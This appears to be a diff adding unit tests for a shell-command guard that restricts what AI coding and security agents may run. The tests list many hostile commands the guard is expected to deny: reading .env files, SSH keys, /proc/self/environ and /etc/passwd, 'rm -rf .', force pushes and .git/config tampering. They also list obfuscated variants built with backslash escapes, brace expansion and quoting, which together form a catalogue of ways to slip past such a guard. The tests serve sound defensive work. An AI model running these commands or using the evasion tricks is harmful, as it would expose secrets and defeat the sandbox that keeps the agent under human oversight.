+});
+
+describe('security-agent read-only command guard policy', () => {
+  it('returns a default-deny read-only policy with shell syntax denied', () => {
+    const policy = getCommandGuardPolicy('security-agent');
+    expect(policy).toMatchObject({
+      policyName: 'security-agent-read-only',
+      defaultDeny: true,
+    });
+    expect(policy?.terminalDenied).toEqual(
+      expect.arrayContaining([
+        '*$*',
+        '*`*',
+        '*;*',
+        '*|*',
+        '*&*',
+        '*&&*',
+        '*||*',
+        '*>*',
+        '*<*',
+        '*\n*',
+        "*'*",
+        '*"*',
+        '*{*..*}*',
+        '*{*,*}*',
+      ])
+    );
+  });
+
+  it('allows read-only inspection commands and denies writes, network, and expansion', () => {
+    const policy = getCommandGuardPolicy('security-agent');
+    if (!policy) throw new Error('Expected security-agent command guard policy');
+    const permissions = getCommandGuardPermissions(policy, '/workspace/app');
+    expect(permissions).toMatchObject({
+      edit: 'deny',
+      webfetch: 'deny',
+      websearch: 'deny',
+      codesearch: 'deny',
+      read: { '*': 'allow', '*.env': 'deny', '*.env.*': 'deny' },
+    });
+    expect(permissions.bash).toMatchObject({ '*': 'deny' });
+    const bash = permissions.bash as Record<string, 'allow' | 'deny'>;
+    expect(resolveCommandGuardBashPermission(bash, 'ls src')).toBe('allow');
+    expect(resolveCommandGuardBashPermission(bash, 'git status')).toBe('allow');
+    expect(resolveCommandGuardBashPermission(bash, 'git log --oneline')).toBe('allow');
+    expect(resolveCommandGuardBashPermission(bash, 'cat package.json')).toBe('deny');
+    expect(resolveCommandGuardBashPermission(bash, 'head -n 5 package.json')).toBe('deny');
+    expect(resolveCommandGuardBashPermission(bash, 'rg -n foo src')).toBe('deny');
+    expect(resolveCommandGuardBashPermission(bash, 'grep -rn foo src')).toBe('deny');
+    expect(resolveCommandGuardBashPermission(bash, 'git push origin main')).toBe('deny');
+    expect(resolveCommandGuardBashPermission(bash, 'git log --output=/tmp/out')).toBe('deny');
+    expect(resolveCommandGuardBashPermission(bash, 'cat file.txt > out.txt')).toBe('deny');
+    expect(resolveCommandGuardBashPermission(bash, 'cat $KILOCODE_TOKEN')).toBe('deny');
+    expect(resolveCommandGuardBashPermission(bash, 'curl https://example.com')).toBe('deny');
+    expect(resolveCommandGuardBashPermission(bash, 'rm -rf .')).toBe('deny');
+    expect(resolveCommandGuardBashPermission(bash, 'uniq in.txt out.txt')).toBe('deny');
+    expect(resolveCommandGuardBashPermission(bash, 'ls & cat package.json')).toBe('deny');
+    expect(resolveCommandGuardBashPermission(bash, 'ls & git push origin main')).toBe('deny');
+  });
+
+  it('resolves split git options and short option bundles', () => {
+    const policy = getCommandGuardPolicy('security-agent');
+    if (!policy) throw new Error('Expected security-agent command guard policy');
+    const permissions = getCommandGuardPermissions(policy, '/workspace/app');
+    const bash = permissions.bash as Record<string, 'allow' | 'deny'>;
+
+    for (const command of [
+      'git log --outp\\ut=/tmp/out',
+      'git log --o\\utput=/tmp/out',
+      'git diff --ex\\t-diff HEAD',
+      'git show --ou\\tput=/tmp/out HEAD',
+      'git diff \\-\\-ext-diff HEAD',
+      'git grep \\-\\-open-files-in-pager=./script pattern',
+      'git grep --o\\pen-files-in-pager=./script pattern',
+      'git grep --op=./script pattern',
+      'git grep --ope=./script pattern',
+      'git grep -O./script pattern',
+      'git grep -O ./script pattern',
+      'git grep \\-\\O./script pattern',
+      'git grep -\\O./script pattern',
+      'git grep -nO./script pattern',
+      'git grep -n\\O./script pattern',
+      'git grep -i\\nO./script pattern',
+      'git grep -inO./script pattern',
+      'git grep -sO./script pattern',
+      'git grep -xO./script pattern',
+      'git grep -uO./script pattern',
+      'git grep -sxO./script pattern',
+      'git grep -in\\O./script pattern',
+      'git grep -inrO./script pattern',
+      'git grep -n foo src',
+      'git grep -in foo src',
+      'git grep -rn foo src',
+      'git grep --only-matching foo src',
+      'git diff --no-index package.json README.md',
+      'git diff --no\\-index package.json README.md',
+      'git diff --n\\o-index package.json README.md',
+    ]) {
+      expect(resolveCommandGuardBashPermission(bash, command), command).toBe('deny');
+    }
+
+    for (const command of [
+      'git log --oneline -5',
+      'git diff --no-ext-diff --no-textconv HEAD',
+      'git show HEAD:src/app.ts',
+    ]) {
+      expect(resolveCommandGuardBashPermission(bash, command), command).toBe('allow');
+    }
+  });
+
+  it('resolves brace expansion in allowed commands', () => {
+    const policy = getCommandGuardPolicy('security-agent');
+    if (!policy) throw new Error('Expected security-agent command guard policy');
+    const permissions = getCommandGuardPermissions(policy, '/workspace/app');
+    const bash = permissions.bash as Record<string, 'allow' | 'deny'>;
+
+    for (const command of [
+      'ls {package.json,tsconfig.json}',
+      'cat {package.json,tsconfig.json}',
+      'git diff --{o..o}utput=/tmp/out HEAD',
+      'git log {HEAD,main}',
+      'git show HEAD:{package.json,tsconfig.json}',
+    ]) {
+      expect(resolveCommandGuardBashPermission(bash, command), command).toBe('deny');
+    }
+
+    expect(resolveCommandGuardBashPermission(bash, 'git log --oneline -5')).toBe('allow');
+  });
+
+  it('resolves restricted file paths and search commands', () => {
+    const policy = getCommandGuardPolicy('security-agent');
+    if (!policy) throw new Error('Expected security-agent command guard policy');
+    const permissions = getCommandGuardPermissions(policy, '/workspace/app');
+    const bash = permissions.bash as Record<string, 'allow' | 'deny'>;
+
+    for (const command of [
+      'cat .env',
+      'head .env.test',
+      'tail -n 5 .env.production',
+      'grep SECRET .env',
+      'rg SECRET .env',
+      'jq . .env',
+      'git show HEAD:.env',
+      'git grep SECRET .env',
+      'cat src/.env',
+      'cat foo.env',
+      'cat foo.env*',
+      'cat .env.example',
+      'cat .envrc',
+      'cat .env*',
+      'cat *.env',
+      'cat */.env',
+      'cat .\\env',
+      'cat .\\env.txt',
+      'cat .e\\nv',
+      'cat .e\\nv.txt',
+      'cat \\.env',
+      'cat .e*',
+      'cat .*',
+      'cat src/.e*',
+      'cat *.e*',
+      'cat foo.e*',
+      'cat foo.?nv',
+      'cat foo.[e]nv',
+      'cat .\\e*',
+      'cat .ssh/id_rsa',
+      'cat ~/.ssh/id_rsa',
+      'cat ~/.config/gh/hosts.yml',
+      'cat /proc/self/environ',
+      'head -n 1 /proc/self/environ',
+      'cat /etc/passwd',
+      'head .e\\nv.txt',
+      'head .\\env.local',
+      'git show HEAD:.e\\nv',
+      'git show HEAD:.github/workflows/ci.yml',
+      'grep -r SECRET .',
+      'grep --recursive SECRET .',
+      'grep -rn environment src',
+      'rg --hidden --no-ignore SECRET .',
+      'rg -nuu SECRET .',
+      'rg -u -u SECRET .',
+      'rg --unrestricted --unrestricted SECRET .',
+      'wc --files0-from=/proc/self/environ',
+      'wc --files0-from=.ssh/id_rsa',
+      'cat {.,}env',
+      'cat {,.}env',
+      'cat {.e,}*',
+      'cat {/,}proc/self/environ',
+      'cat {.,}ssh/id_rsa',
+      "cat '.e'*",
+      "cat ''.e*",
+      'cat "".e*',
+      "cat ''/proc/self/environ",
+      'git show HEAD:".e"nv',
+      'git show HEAD:".github/workflows/ci.yml"',
+      'ls .env',
+      'ls .e*',
+      'ls .\\env',
+      'ls .\\env.local',
+      'ls .\\ssh',
+      'ls ./src/app.ts',
+      'ls /proc/self/environ',
+      'ls ~/.ssh',
+      'ls --files0-from=/proc/self/environ',
+      'git show HEAD:foo.env',
+    ]) {
+      expect(resolveCommandGuardBashPermission(bash, command), command).toBe('deny');
+    }
+
+    for (const command of [
+      'ls src/environment.ts',
+      'ls docs/env.md',
+      'ls package.json',
+      'pwd',
+      'cd src',
+      'echo ok',
+      'git show HEAD:src/app.ts',
+      'git diff --no-ext-diff --no-textconv HEAD',
+      'git log --oneline -5',
+      'git status',
+      'git ls-files',
+    ]) {
+      expect(resolveCommandGuardBashPermission(bash, command), command).toBe('allow');
     }
   });
 });
@@ -726,6 +1537,17 @@ describe('security-remediation push command guard policy', () => {
       'mv /tmp/evil .git/./config',
       'sed -i s/a/b/ .git//////config /tmp/x',
       'mv /tmp/payload .git/./././config',
+      'rg --pre sh src',
+      'rg --pre=sh src',
+      'rg -n --pre /bin/sh src',
+      'rg --pre-glob foo src',
+      'rg\t--pre sh src',
+      'rg --\\pre sh src',
+      'git push {origin,--force} main',
+      'git {p..p}ush --force',
+      'git {c..c}onfig remote.origin.mirror true',
+      'cp /tmp/evil .{g..g}it/{c..c}onfig',
+      'find . {-exec,sh,-c,id,+}',
     ]) {
       expect(resolveCommandGuardBashPermission(permissions, command), command).toBe('deny');
     }
@@ -814,8 +1636,91 @@ describe('security-remediation push command guard policy', () => {
       'cp config.example.json config.test.json',
       'mv src/config.ts src/conf.ts',
       'touch src/config.ts',
+      'rg -n createSession src',
+      'rg --pretty createSession src',
     ]) {
       expect(resolveCommandGuardBashPermission(permissions, command), command).toBe('allow');
     }
+  });
+});
+
+describe('command guard permission payload budget', () => {
+  // Linux `execve` rejects a single argument or environment string longer than
+  // MAX_ARG_STRLEN (131,072 bytes) with E2BIG. KILO_CONFIG_CONTENT carries the
+  // serialized permission map alongside provider, MCP server, and agent
+  // configuration, so the guard's serialized permission map must stay well
+  // below that kernel limit to leave headroom for the rest of the config.
+  const PERMISSION_BUDGET_BYTES = 96 * 1024;
+  const bitbucketReviewId = '123e4567-e89b-12d3-a456-426614174023';
+
+  type GuardCase = {
+    name: string;
+    policy: CommandGuardPolicy;
+    reviewId?: string;
+    publisherRules: boolean;
+  };
+
+  const github = getCommandGuardPolicy('code-review', 'github', undefined, {
+    repo: 'o/r',
+    number: 7,
+  });
+  const gitlab = getCommandGuardPolicy('code-review', 'gitlab');
+  const bitbucket = getCommandGuardPolicy('code-review', 'bitbucket', bitbucketReviewId);
+  const securityRemediation = getCommandGuardPolicy('security-remediation', 'github');
+  const securityAgent = getCommandGuardPolicy('security-agent');
+  if (!github || !gitlab || !bitbucket || !securityRemediation || !securityAgent) {
+    throw new Error('Expected command guard policies');
+  }
+
+  const cases: GuardCase[] = [
+    { name: 'code-review github pull request', policy: github, publisherRules: true },
+    { name: 'code-review gitlab', policy: gitlab, publisherRules: false },
+    {
+      name: 'code-review bitbucket',
+      policy: bitbucket,
+      reviewId: bitbucketReviewId,
+      publisherRules: false,
+    },
+    { name: 'security-remediation github', policy: securityRemediation, publisherRules: false },
+    { name: 'security-agent read-only', policy: securityAgent, publisherRules: false },
+  ];
+
+  function composedPayload(entry: GuardCase): string {
+    const guardPermissions = getCommandGuardPermissions(
+      entry.policy,
+      '/workspace/app',
+      entry.reviewId
+    );
+    const permission: Record<string, unknown> = {
+      ...CONTROL_PLANE_SANDBOX_PERMISSION,
+      question: 'deny',
+      ...guardPermissions,
+    };
+    const guardBash = guardPermissions.bash;
+    if (entry.publisherRules && typeof guardBash === 'object') {
+      permission.bash = { ...guardBash, ...buildGitHubReviewBashRules() };
+    }
+    return JSON.stringify({ permission });
+  }
+
+  it('keeps every policy permission map within the argument budget', () => {
+    for (const entry of cases) {
+      const payload = composedPayload(entry);
+      expect(Buffer.byteLength(payload, 'utf8'), entry.name).toBeLessThanOrEqual(
+        PERMISSION_BUDGET_BYTES
+      );
+    }
+  });
+
+  it('passes the composed GitHub permission payload to /bin/sh without E2BIG', () => {
+    const entry = cases[0];
+    if (!entry) throw new Error('Expected code-review github case');
+    const payload = composedPayload(entry);
+    expect(Buffer.byteLength(payload, 'utf8')).toBeLessThanOrEqual(PERMISSION_BUDGET_BYTES);
+    const result = spawnSync('/bin/sh', ['-c', 'true'], {
+      env: { ...process.env, KILO_CONFIG_CONTENT: payload, OPENCODE_CONFIG_CONTENT: payload },
+    });
+    expect(result.error).toBeUndefined();
+    expect(result.status).toBe(0);
   });
 });
